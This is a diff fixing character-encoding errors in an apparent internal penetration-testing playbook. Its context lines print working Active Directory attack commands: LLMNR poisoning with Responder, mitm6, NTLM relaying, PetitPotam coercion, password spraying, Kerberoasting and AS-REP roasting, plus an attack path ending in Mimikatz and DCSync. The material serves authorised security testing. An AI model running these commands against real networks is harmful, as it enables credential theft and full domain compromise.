@@ -71,7 +71,7 @@ nmap -sn 192.168.0.0/16 -oG internal_hosts_192.gnmap
 # Extract live hosts
 grep "Status: Up" internal_hosts.gnmap | awk '{print $2}' > live_hosts.txt
 
-# Port scan live hosts â€” top 1000 ports
+# Port scan live hosts — top 1000 ports
 nmap -sS -sV -T4 -iL live_hosts.txt -oA internal_tcp_scan
 
 # Service-specific scans
@@ -131,19 +131,19 @@ impacket-mssqlclient 'corp.local/testuser:Password123@10.0.0.20' -windows-auth
 ### Captura de Credenciales de Red
 
 ```bash
-# Responder â€” LLMNR/NBT-NS/mDNS poisoning
+# Responder — LLMNR/NBT-NS/mDNS poisoning
 sudo responder -I eth0 -dwPv
 
 # Capture NTLMv2 hashes from Responder logs
 cat /usr/share/responder/logs/NTLMv2-*.txt
 
-# mitm6 â€” IPv6 DNS takeover
+# mitm6 — IPv6 DNS takeover
 sudo mitm6 -d corp.local
 
-# ntlmrelayx â€” relay captured credentials
+# ntlmrelayx — relay captured credentials
 impacket-ntlmrelayx -tf smb_targets.txt -smb2support -socks
 
-# PetitPotam â€” coerce NTLM authentication
+# PetitPotam — coerce NTLM authentication
 python3 PetitPotam.py -u 'testuser' -p 'Password123' -d corp.local \
   attacker_ip 10.0.0.5
 ```
@@ -159,12 +159,12 @@ hashcat -m 5600 ntlmv2_hashes.txt /usr/share/wordlists/rockyou.txt \
 netexec smb 10.0.0.5 -u users.txt -p 'Spring2025!' --no-bruteforce
 netexec smb 10.0.0.5 -u users.txt -p 'Company2025!' --no-bruteforce
 
-# Kerberoasting â€” target service accounts
+# Kerberoasting — target service accounts
 impacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5 \
   -outputfile kerberoast_hashes.txt
 hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt
 
-# AS-REP Roasting â€” target accounts without pre-auth
+# AS-REP Roasting — target accounts without pre-auth
 impacket-GetNPUsers 'corp.local/' -usersfile users.txt -dc-ip 10.0.0.5 \
   -outputfile asrep_hashes.txt
 hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt
@@ -264,10 +264,10 @@ echo "PENTEST-PROOF-INTERNAL-$(date +%Y%m%d)" > /tmp/proof.txt
 ```
 Attack Path 1: Domain Compromise via LLMNR Poisoning
   Step 1: LLMNR/NBT-NS poisoning captured NTLMv2 hash (T1557.001)
-  Step 2: Hash cracked offline â€” user: jsmith, password: Welcome2025!
-  Step 3: jsmith had local admin on WS042 â€” lateral movement via PsExec (T1021.002)
+  Step 2: Hash cracked offline — user: jsmith, password: Welcome2025!
+  Step 3: jsmith had local admin on WS042 — lateral movement via PsExec (T1021.002)
   Step 4: Mimikatz extracted DA credentials from WS042 memory (T1003.001)
-  Step 5: DCSync with DA credentials â€” all domain hashes extracted (T1003.006)
+  Step 5: DCSync with DA credentials — all domain hashes extracted (T1003.006)
   Impact: Complete domain compromise from unauthenticated network position
 ```
 
